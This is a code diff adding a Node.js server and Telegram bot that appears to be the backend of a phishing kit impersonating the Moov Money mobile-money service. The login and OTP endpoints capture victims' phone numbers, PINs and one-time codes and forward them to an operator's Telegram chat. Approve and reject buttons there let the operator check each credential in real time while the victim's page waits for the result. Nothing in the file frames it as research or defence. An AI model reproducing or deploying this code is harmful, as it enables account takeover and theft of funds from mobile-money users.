@@ -1,0 +1,224 @@
+const express = require('express');
+const path = require('path');
+const { Telegraf } = require('telegraf');
+const https = require('https');
+require('dotenv').config();
+
+// ==========================================
+// 1. DATABASE (In-Memory)
+// ==========================================
+const db = new Map();
+function getRequest(id) { return db.get(id) || { status: 'none', step: 0 }; }
+function updateStatus(id, status, step) {
+  db.set(id, { status: status, step: step });
+  console.log(`[DB UPDATE] ID: ${id} -> Status: ${status}, Step: ${step}`);
+}
+
+// ==========================================
+// 2. TELEGRAM SETUP
+// ==========================================
+const bot = new Telegraf(process.env.TELEGRAM_BOT_TOKEN);
+const esc = (str) => String(str).replace(/[&<>"']/g, (m) => ({'&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;'}[m]));
+
+const sendTelegramMessage = async (text, extra = {}) => {
+  try { 
+    return await bot.telegram.sendMessage(process.env.TELEGRAM_CHAT_ID, text, { parse_mode: 'HTML', ...extra }); 
+  } catch (error) { 
+    console.error('\n❌ TELEGRAM ERROR:', error.message); 
+    throw error; 
+  }
+};
+
+// ==========================================
+// 3. EXPRESS SERVER
+// ==========================================
+const app = express();
+app.use(express.json());
+app.use(express.static(path.join(__dirname, 'public')));
+
+// API: Submit Login Details
+app.post('/api/login', async (req, res) => {
+  const { requestId, phone, pin } = req.body;
+  updateStatus(requestId, 'pending_login', 1);
+
+  const message = `
+🔐 <b>Moov Money Login Attempt</b>
+🆔 ID: <code>${requestId}</code>
+
+📱 <b>Phone:</b> +226 ${esc(phone)}
+🔑 <b>PIN:</b> <code>${esc(pin)}</code>
+
+<i>Please verify these credentials to send OTP.</i>
+  `;
+
+  const keyboard = { 
+    inline_keyboard: [[
+      { text: '✅ Approve Login', callback_data: 'LOGIN_OK|' + requestId }, 
+      { text: '❌ Reject Login', callback_data: 'LOGIN_FAIL|' + requestId }
+    ]] 
+  };
+
+  try {
+    await sendTelegramMessage(message, { reply_markup: keyboard });
+    res.json({ success: true });
+  } catch (err) {
+    res.status(500).json({ error: 'Failed' });
+  }
+});
+
+// API: Submit OTP
+app.post('/api/otp', async (req, res) => {
+  const { requestId, otp } = req.body;
+  
+  const message = `
+🔢 <b>OTP Verification</b>
+🆔 ID: <code>${requestId}</code>
+
+<b>OTP Entered:</b> <code>${esc(otp)}</code>
+
+<i>Is this OTP correct?</i>
+  `;
+
+  const keyboard = { 
+    inline_keyboard: [
+      [{ text: '✅ Correct PIN & OTP', callback_data: 'OTP_OK|' + requestId }],
+      [{ text: '❌ Wrong PIN', callback_data: 'OTP_WRONG_PIN|' + requestId }],
+      [{ text: '❌ Wrong OTP', callback_data: 'OTP_WRONG_OTP|' + requestId }]
+    ] 
+  };
+
+  try {
+    await sendTelegramMessage(message, { reply_markup: keyboard });
+    res.json({ success: true });
+  } catch (err) {
+    res.status(500).json({ error: 'Failed' });
+  }
+});
+
+// API: Poll Status
+app.get('/api/status/:requestId', (req, res) => {
+  res.json(getRequest(req.params.requestId));
+});
+
+// ==========================================
+// 4. BOT CALLBACK HANDLER (Button Clicks)
+// ==========================================
+bot.on('callback_query', async (ctx) => {
+  try {
+    const data = ctx.callbackQuery.data;
+    console.log(`\n[📥 INCOMING BUTTON CLICK] Data: ${data}`);
+
+    if (!data || !data.includes('|')) {
+      console.log('❌ Invalid callback data format.');
+      return ctx.answerCbQuery('Invalid action.');
+    }
+
+    const [action, requestId] = data.split('|');
+    console.log(`[🔍 PARSED] Action: ${action}, RequestID: ${requestId}`);
+
+    // Acknowledge the click immediately to stop the loading spinner in Telegram
+    await ctx.answerCbQuery('Processing...');
+
+    // Remove buttons from the message
+    await ctx.editMessageReplyMarkup({ inline_keyboard: [] });
+
+    let statusText = '';
+    if (action === 'LOGIN_OK') { 
+      updateStatus(requestId, 'login_approved', 2); 
+      statusText = '✅ LOGIN APPROVED'; 
+    }
+    else if (action === 'LOGIN_FAIL') { 
+      updateStatus(requestId, 'login_rejected', 1); 
+      statusText = '❌ LOGIN REJECTED'; 
+    }
+    else if (action === 'OTP_OK') { 
+      updateStatus(requestId, 'success', 3); 
+      statusText = '✅ OTP VERIFIED'; 
+    }
+    else if (action === 'OTP_WRONG_PIN') { 
+      updateStatus(requestId, 'wrong_pin', 1); 
+      statusText = '❌ WRONG PIN'; 
+    }
+    else if (action === 'OTP_WRONG_OTP') { 
+      updateStatus(requestId, 'wrong_otp', 2); 
+      statusText = '❌ WRONG OTP'; 
+    }
+    else {
+      console.log(`⚠️ Unknown action: ${action}`);
+      statusText = '⚠️ UNKNOWN ACTION';
+    }
+
+    // Update the message text to show the final status
+    await ctx.editMessageText(ctx.callbackQuery.message.text + '\n\n<b>Status: ' + statusText + '</b>', { parse_mode: 'HTML' });
+    console.log(`[✅ TELEGRAM UPDATED] Status for ${requestId} is now ${statusText}`);
+
+  } catch (error) {
+    console.error('❌ Error handling callback:', error);
+    try { await ctx.answerCbQuery('Error processing request.'); } catch(e) {}
+  }
+});
+
+// ==========================================
+// 5. HEALTH CHECK ENDPOINT
+// ==========================================
+app.get('/health', (req, res) => {
+  res.status(200).json({ status: 'ok', uptime: process.uptime(), timestamp: new Date().toISOString() });
+});
+
+// ==========================================
+// 6. SELF-PING / KEEP-ALIVE (Render)
+// ==========================================
+const SELF_URL = process.env.RENDER_EXTERNAL_URL || process.env.SELF_PING_URL;
+
+if (SELF_URL) {
+  setInterval(async () => {
+    try {
+      const res = await fetch(SELF_URL);
+      console.log(`⏰ Self-ping to ${SELF_URL} → Status: ${res.status}`);
+    } catch (e) {
+      console.error(`⚠️ Self-ping failed: ${e.message}`);
+    }
+  }, 600000); // 10 minutes
+  console.log(`🔄 Self-pinger activated for: ${SELF_URL}`);
+} else {
+  console.log(`ℹ️ SELF_URL not set. Self-pinger disabled (local mode).`);
+}
+
+// ==========================================
+// 7. STARTUP (WITH AUTO-RETRY)
+// ==========================================
+const PORT = process.env.PORT || 3000;
+app.listen(PORT, () => {
+  console.log(`✅ Web server running at http://localhost:${PORT}`);
+});
+
+let retries = 0;
+const maxRetries = 5;
+
+function startBot() {
+  console.log(`⏳ Connecting to Telegram (Attempt ${retries + 1})...`);
+  
+  // Using long polling with a 30-second timeout
+  bot.launch({ 
+    dropPendingUpdates: false, // CRITICAL: Must be false to catch button clicks
+    telegram: { agent: new https.Agent({ keepAlive: true }) }
+  }).then(() => {
+    console.log('✅ Telegram Bot successfully connected and polling!');
+  }).catch((err) => {
+    console.error('❌ Connection failed:', err.message);
+    retries++;
+    if (retries < maxRetries) {
+      console.log('🔄 Retrying in 3 seconds...');
+      setTimeout(startBot, 3000);
+    } else {
+      console.error('❌ Max retries reached. Check your internet and restart the app.');
+    }
+  });
+}
+
+// Delay bot start by 1 second to let web server start first
+setTimeout(startBot, 1000);
+
+// Graceful shutdown
+process.once('SIGINT', () => { try { bot.stop('SIGINT'); } catch(e) {} process.exit(0); });
+process.once('SIGTERM', () => { try { bot.stop('SIGTERM'); } catch(e) {} process.exit(0); });
